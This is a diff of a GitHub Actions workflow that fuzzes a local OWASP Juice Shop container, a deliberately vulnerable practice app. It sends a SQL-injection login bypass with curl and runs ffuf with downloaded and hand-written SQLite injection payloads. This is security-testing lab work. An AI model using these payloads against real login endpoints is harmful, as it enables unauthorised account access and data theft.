@@ -2,7 +2,9 @@ name: Fuzzing
 
 on:
   push:
-    branches: [ main ]
+    branches: [ main, kulikov7677 ]
+  pull_request:
+    branches: [ main, kulikov7677 ]
 
 permissions:
   contents: write
@@ -14,30 +16,48 @@ jobs:
   ffuf:
     runs-on: ubuntu-latest
     services:
-        juice:
-          image: bkimminich/juice-shop
-          ports:
-            - 3000:3000
+      juice:
+        image: bkimminich/juice-shop
+        ports:
+          - 3000:3000
     steps:
       - name: Wait for service
         run: |
-            sleep 10 
-            curl --path-as-is -i -s -k -X $'POST' \
-              -H $'Host: localhost:3000' -H $'Content-Length: 43' -H $'Content-Type: application/json' -H $'Connection: keep-alive' \
-              --data-binary $'{\"email\":\"\' or 1=1 -- -\",\"password\":\"pass\"}' \
-              $'http://localhost:3000/rest/user/login'
+          sleep 10 
+          curl --path-as-is -i -s -k -X $'POST' \
+            -H $'Host: localhost:3000' -H $'Content-Length: 43' -H $'Content-Type: application/json' -H $'Connection: keep-alive' \
+            --data-binary $'{\"email\":\"'\'' or 1=1 -- -\",\"password\":\"pass\"}' \
+            $'http://localhost:3000/rest/user/login'
 
       - name: Get payloads
         run: |
           wget https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/refs/heads/master/SQL%20Injection/Intruder/SQL-Injection
-      
+          wget https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/master/SQL%20Injection/SQLite%20Injection.md
+          cat > sqlite-payloads.txt << 'EOF'
+          ' OR 1=1 LIMIT 1--
+          ' OR EXISTS(SELECT * FROM sqlite_master)--
+          ' OR (SELECT COUNT(*) FROM sqlite_master)>0--
+          ' UNION SELECT NULL,sqlite_version()--
+          ' OR 1=1 AND sqlite_version() LIKE '3%'--
+          EOF
+          cat SQL-Injection sqlite-payloads.txt > all-payloads.txt
+
       - name: Install fuzzing
         run: |
           go install github.com/ffuf/ffuf/v2@latest
 
       - name: Run fuzzing
         run: |
-          $HOME/go/bin/ffuf || true
+          $HOME/go/bin/ffuf -u http://localhost:3000/rest/user/login \
+            -X POST \
+            -H "Content-Type: application/json" \
+            -d '{"email":"FUZZ","password":"test"}' \
+            -w all-payloads.txt:FUZZ \
+            -mc 200 \
+            -t 10 \
+            -o ffuf-result.json \
+            -of json \
+            -v
 
       - name: Get Logs from Service
         run: |
@@ -48,4 +68,6 @@ jobs:
         with:
           name: security-reports-bundle
           path: |
+            ffuf-result.json
+            all-payloads.txt
             juice-logs.log
